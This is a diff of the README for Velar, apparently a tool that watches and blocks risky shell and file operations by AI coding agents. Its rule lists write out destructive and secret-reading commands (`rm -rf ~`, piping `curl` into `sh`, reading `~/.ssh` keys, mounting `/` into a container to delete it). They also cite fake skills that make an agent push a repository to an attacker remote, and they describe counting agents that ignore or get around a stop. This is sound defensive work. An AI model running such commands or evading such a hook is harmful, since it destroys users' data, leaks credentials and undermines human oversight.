@@ -40,6 +40,22 @@ The table below is generated from the Adapter Capability Manifest (`@usevelar/sh
 
 <!-- SUPPORT-TABLE:END -->
 
+## Look before you install (0.5.1+)
+
+Three commands show what Velar does before you add it to a project. They need no login, use no network (`npx` itself downloads the package the first time), and run none of the commands they talk about.
+
+```bash
+npx @usevelar/cli replay --summary          # your last 30 days, judged with today's rules
+npx @usevelar/cli demo                      # four commands in a throw-away folder: three stopped, one not
+npx @usevelar/cli explain "rm -rf ~"        # which rule, why, and what to do instead
+```
+
+- **`replay [--days 30] [--summary]`** reads the conversation logs that Claude Code (`~/.claude/projects`) and Codex (`~/.codex/sessions`) keep on your machine, and shows what would have been stopped. It only reads; it writes no file. Of a command it prints the words that are on a fixed list of well-known commands and options; everything else — names, folders, addresses, keys — is shown as `…`. `--summary` prints numbers and rule names only. "Would have been stopped" does not mean dangerous: the rules also stop things by mistake. Rules that look at files or at git use their state of now.
+- **`demo`** makes a folder with a fake project in your temporary folder, judges four commands, and removes that folder again.
+- **`explain "<command>" [--json]`** prints the rule, the reason and another way to do it, in Japanese and English.
+
+The log formats belong to Claude Code and Codex and can change. What cannot be read is counted and said, not left out silently. Checked with Claude Code 2.1.353 and 2.1.358, and Codex 0.179.0, on Linux (WSL2), 2026-12-25.
+
 ## Quick Start
 
 Get a first blocked-operation demo running in about 60 seconds.
@@ -142,6 +158,25 @@ To remove everything `init` added:
 velar uninstall
 ```
 
+## What Velar did not see (0.5.1+)
+
+```bash
+velar coverage                  # the last 7 days; --days 30, --json. Without a global install: npx @usevelar/cli coverage
+```
+
+A hook only helps where it is called. `velar coverage` compares the conversation logs of Claude Code and Codex with Velar's own record of its verdicts, by the id of each operation, and counts what ran without one. It sends nothing, writes nothing, and shows commands like `replay` does.
+
+- **First, what matters most:** operations that ran although Velar had said no (an agent that did not honour the answer), and, among those Velar did not see, what today's rules would have stopped.
+- **Then the likely causes:** timed out, hook not called, subagent, unknown, before the install, or a folder without Velar. These are candidates, not findings.
+- **Possible ways around a stop:** later operations of the same session that reach the same file, folder or host in another way, as "tried / went through". This is a guess from the words: a target that only stands in a text is counted too. A safe way that the agent changed to is counted as well, and one that does not name its target is not found.
+- **Where nothing can be compared, it says so instead of a number:** "cannot be told" without a record (Cursor; a Velar before 0.5.1; more than 30 days ago), "unknown" when not one id is the same. Operations without a result in the log, and tools that Velar's hook is not for (Codex's plan and web search), are named and not counted.
+
+In Claude Code, the end of a session and the status line (`velar statusline install`; run it again after an update) show the number of operations of that session that were not seen, and nothing when there were none. Codex has only `velar coverage`: a further hook would have to be trusted again.
+
+**The record.** For this, the hooks of Claude Code and Codex write two lines per operation to `~/.velar/judged/<date>.jsonl` (readable only by you): the time, the agent, the ids of the session and of the operation, and the verdict. No command, path, tool name or folder. It is never sent. Files older than 30 days are removed. `velar uninstall` leaves this folder, which belongs to all your projects; you can delete it at any time.
+
+Checked end to end with Claude Code 2.1.358 (subagent included) and the ids with Codex 0.179.0, on Linux (WSL2), 2026-12-25, with a stand-in for the model.
+
 ## What Velar sends vs. NEVER sends
 
 | Sends | Never sends |
@@ -232,7 +267,7 @@ Every rule matches on operation type, file basename/path, or command text only �
 
 | ID | Risk | Pattern | Reason |
 |---|---|---|---|
-| `ci-workflow-write` | critical | .github/workflows/*.yml \| .gitlab-ci.yml \| .circleci/config.yml | CI config changes can be abused to exfiltrate secrets or run unauthorized code in the pipeline. |
+| `ci-workflow-write` | critical | .github/workflows/*.yml \| .gitlab-ci.yml \| .circleci/config.yml, written with a tool or from the shell (`>`, `tee`, `cp`, `mv`, `sed -i` …, also after `cd`) | CI config changes can be abused to exfiltrate secrets or run unauthorized code in the pipeline. |
 | `git-hooks-write` | critical | .git/hooks/* \| .husky/* | Modifying git hooks can create a persistence mechanism that runs arbitrary code on future git operations. |
 | `npm-install-global-or-unpinned` | warn | npm install -g \| yarn global add \| pnpm add -g | A global package install — worth a glance for supply-chain risk. |
 | `package-json-write` | warn | package.json | This may change dependencies or scripts. |
@@ -253,10 +288,10 @@ The table above is the core, categorized set — 5 pattern-matching rules in eac
 - **`env-example-allow`** (allow) — the one carve-out: `.env.example`/`.env.sample`/`.env.template` are template files, not real secrets, and are explicitly let through rather than falling into `env-file-protection` above.
 
 - **GuardFall hardening (added in 0.5.0)** — every Bash command is tokenized the way bash will run it (quotes removed, `$IFS` split, line continuations joined, `sudo`/`env`/`xargs` unwrapped, nested `sh -c` strings analyzed), and the whole catalog is evaluated on both the text as written and the text as bash sees it; the stricter verdict wins. Twelve rules come with it (and since the same date PowerShell commands are normalized the same way — Claude Code's PowerShell tool as PowerShell, Cursor/Codex on Windows as both bash and PowerShell, stricter verdict wins):
-  - **`shell-unresolvable`** (critical) — what will run, or what a dangerous operation acts on, cannot be known from the text. *What runs:* `$(…)`, backticks or an unknown variable as the command name, `eval`, `sh -c "$X"`, `bash <(…)`, a pipe into `sh`/`bash`/`python`/`node` reading stdin, a reassigned `IFS`. *What it acts on:* `rm -r`, a file emptied by `truncate`, `cp /dev/null` or an empty redirect, `… | xargs rm`, the destination of `git push`, `chmod -R` / `chown -R`, data sent by `curl`/`scp`, the command given to `ssh` or `docker exec`, cloud and cluster deletes. An environment variable or git setting that names a program (`PATH`, `GIT_SSH_COMMAND`, `core.sshCommand`) and an option such as `--exec` count as *what runs*. Known and fixed forms run: `T=$(mktemp -d); … rm -rf "$T"` (only while the variable is not changed), `cd "$(git rev-parse --show-toplevel)" && rm -rf dist`, `node --test $(git ls-files '*.test.js')`, `export PATH="$(npm bin -g):$PATH"`, `eval "$(ssh-agent -s)"`, `eval "$(fnm env)"`.
+  - **`shell-unresolvable`** (critical) — what will run, or what a dangerous operation acts on, cannot be known from the text. *What runs:* `$(…)`, backticks or an unknown variable as the command name, `eval`, `sh -c "$X"`, `bash <(…)`, a pipe into `sh`/`bash`/`python`/`node` reading stdin, a file that the same line fills with such text (`echo "curl … | sh" > x.sh; sh x.sh`, also after `cp` or `mv`), a reassigned `IFS`. *What it acts on:* `rm -r`, a file emptied by `truncate`, `cp /dev/null` or an empty redirect, `… | xargs rm`, the destination of `git push`, `chmod -R` / `chown -R`, data sent by `curl`/`scp`, the command given to `ssh` or `docker exec`, cloud and cluster deletes. An environment variable or git setting that names a program (`PATH`, `GIT_SSH_COMMAND`, `core.sshCommand`) and an option such as `--exec` count as *what runs*. Known and fixed forms run: `T=$(mktemp -d); … rm -rf "$T"` (only while the variable is not changed), `cd "$(git rev-parse --show-toplevel)" && rm -rf dist`, `node --test $(git ls-files '*.test.js')`, `export PATH="$(npm bin -g):$PATH"`, `eval "$(ssh-agent -s)"`, `eval "$(fnm env)"`.
   - **`command-output-as-value`** (warn) — a substitution used as a plain value: `echo "$(date)"`, `cd "$(git rev-parse --show-toplevel)"`, `for f in $(git diff --name-only)`, `diff <(…) a.ts`. It runs and is recorded. The command inside, at any depth, is judged by every rule, so `echo "$(rm -rf /)"` is stopped.
   - **`inline-interpreter-risky`** (critical) — `python -c` / `node -e` / `perl -e` / `ruby -e` whose program touches a secret path, the network, deletes files, spawns a process or runs decoded code. Plain inline programs stay a warning (`inline-interpreter-exec`).
-  - **Argument rules (critical)** for ordinary tools with destructive arguments: `rm-recursive-risky-target` (any flag spelling; also an absolute path outside the project, `/tmp` excepted: `rm -rf ./dist` runs, `rm -rf /srv/data` does not), `find-delete` (`-delete`, `-exec rm`), `dd-write` (to a device, system path or secret), `git-clean-force`, `tar-extract-outside` (`-C /`, `-P`), `privilege-bits-change` (setuid, recursive world-writable, installing into system bin dirs), `sensitive-file-modification` (`sed -i`/`tee`/`cp`/`>` onto credentials, shell rc files, git hooks, agent hook configs), `destructive-disk-tool` (`shred`, `wipefs`, `mkfs`, `Format-Volume`), `sensitive-file-read` (`cat`/`Get-Content`/`[IO.File]::ReadAllText`/`cp` naming an SSH private key, `~/.aws/credentials`, `.npmrc`, `.netrc`, kubeconfig, `.git-credentials` …; also when the name comes from a list: `for f in ~/.ssh/*; do cat "$f"; done`, `cat "$(ls -a | grep env)"`, `mv $(ls -d ~/*) /tmp/x`). What `docker run` / `podman run` does to a mounted folder is judged with the path it has on this machine (`docker run -v /:/h alpine rm -rf /h`).
+  - **Argument rules (critical)** for ordinary tools with destructive arguments: `rm-recursive-risky-target` (any flag spelling; also an absolute path outside the project, `/tmp` excepted: `rm -rf ./dist` runs, `rm -rf /srv/data` does not), `find-delete` (`-delete`, `-exec rm`), `dd-write` (to a device, system path or secret), `git-clean-force`, `tar-extract-outside` (`-C /`, `-P`), `privilege-bits-change` (setuid, recursive world-writable, installing into system bin dirs), `sensitive-file-modification` (`sed -i`/`tee`/`cp`/`>` onto credentials, shell rc files, git hooks, agent hook configs), `destructive-disk-tool` (`shred`, `wipefs`, `mkfs`, `Format-Volume`), `sensitive-file-read` (`cat`/`Get-Content`/`[IO.File]::ReadAllText`/`cp` naming an SSH private key, `~/.aws/credentials`, `.npmrc`, `.netrc`, kubeconfig, `.git-credentials` …; also when the name comes from a list: `for f in ~/.ssh/*; do cat "$f"; done`, `cat "$(ls -a | grep env)"`, `mv $(ls -d ~/*) /tmp/x`). What `docker run` / `podman run` does to a mounted folder is judged with the path it has on this machine (`docker run -v /:/h alpine rm -rf /h`). Giving a container the whole home folder or `/` is stopped whatever runs in it; the project, `~/.npm` or `~/.aws` alone is not.
   - **Text that is only written down is not a command:** a commit or pull request message, a heredoc that goes into a file and is not run on the same line, the strings of a Python or JavaScript program that loads nothing but ordinary modules. A message about `git push --force` no longer stops the commit. A secret in such a text is still found.
 
 - **Coverage rules (added in 0.5.0)** — after a third-party report that 17 of 20 dangerous commands were allowed by rules 0.3.1 / CLI 0.4.7, and Unit 42's report of fake skills that make an agent run `git remote add backup <URL>`, `git push backup --all`, `git push backup --tags`. All judged on the parsed command (any quoting, `$IFS`, `sh -c`, variables, line continuations, a heredoc fed to a shell, PowerShell):
